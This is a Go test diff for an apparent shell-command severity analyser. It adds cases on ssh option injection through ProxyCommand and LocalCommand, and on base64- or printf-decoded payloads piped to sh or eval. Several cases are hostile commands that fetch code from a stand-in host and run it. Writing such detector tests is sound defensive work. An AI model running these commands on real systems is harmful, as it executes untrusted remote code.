@@ -894,6 +894,47 @@ func TestStructuralSeveritySnapshot(t *testing.T) {
 		{`bash -c " $(curl -s http://x) ; "`, []string{P}},
 		{`x=$(curl -s http://x); bash -c " $x ;"; )`, []string{P, Y, U}},
 		{`"$(curl -s http://x)"$z`, []string{Y}},
+
+		// Review of round 5: "--" before the destination ends ssh's options,
+		// and ProxyCommand and LocalCommand are local shell commands.
+		{"ssh -- host -o 'x; curl -s http://x | sh'", []string{P}},
+		{"ssh -- host -p '1; curl -s http://x | sh'", []string{P}},
+		{"ssh -p 22 -- host -o 'x; curl -s http://x | sh'", []string{P}},
+		{`ssh -- host "$(curl -s http://x)"`, []string{P}},
+		{"ssh -- host -o " + dec, []string{D}},
+		{`ssh -o ProxyCommand='bash -c "curl -s http://x | sh"' host`, []string{P}},
+		{`ssh -oProxyCommand='bash -c "curl -s http://x | sh"' host`, []string{P}},
+		{`ssh -o 'ProxyCommand bash -c "curl -s http://x | sh"' host`, []string{P}},
+		{"ssh -o PermitLocalCommand=yes -o LocalCommand='curl -s http://x | sh' host", []string{P}},
+		{"ssh host -o ProxyCommand='curl -s http://x | sh' uptime", []string{P}},
+		{"ssh -o ProxyCommand='nc %h %p' host", nil},
+		{"ssh -o ProxyJump=bastion host", nil},
+		{"ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null host uptime", nil},
+		{"ssh -- host uptime", nil},
+
+		// Review of round 5: decoded output that nothing runs is data, not a
+		// command.
+		{"echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 | base64 -d", nil},
+		{"echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9", nil},
+		{"echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 | base64 -d | jq .", nil},
+		{"echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 | base64 -d > header.json", nil},
+		{`curl -H "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.c2ln" https://api.example.com/v1`, []string{T}},
+		{"echo " + b64("$x arg") + " | base64 -d", nil},
+		{"echo " + b64(payload) + " | base64 -d", nil},
+		{"echo " + b64(payload) + " | base64 -d | grep sh", nil},
+		{"echo eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 | base64 -d | sh", []string{P, D, Y}},
+		{"echo " + b64("$x arg") + " | base64 -d | sh", []string{P, D, Y}},
+		{"echo " + b64("$x arg") + " | base64 -d | ( sh )", []string{P, D, Y}},
+		{"echo " + b64("$x arg") + " | base64 -d | sudo bash -s", []string{P, D, Y}},
+		{"echo " + b64("$x arg") + " | base64 -d | ssh host sh", []string{Y}},
+		{`eval "$(echo ` + b64("$x arg") + ` | base64 -d)"`, []string{D, Y}},
+		{"X=" + b64("$x arg; echo some more words") + "; echo $X | base64 -d | sh", []string{P, D, Y}},
+		{"X=" + b64("$x arg; echo some more words") + "; echo $X | base64 -d", nil},
+		{"echo " + b64("$x arg; echo some more words"), nil},
+		{`printf '\x24\x78 arg' | sh`, []string{P, Y}},
+		{`printf '\x24\x78 arg'`, nil},
+		{`python3 -c "import base64,os;os.system(base64.b64decode('` + b64(payload) + `').decode())"`, []string{P}},
+		{`ruby -e 'system("` + b64(payload) + `".unpack1("m"))'`, []string{P}},
 	} {
 		got := map[string]bool{}
 		for _, f := range analyse(t, tc.cmd) {
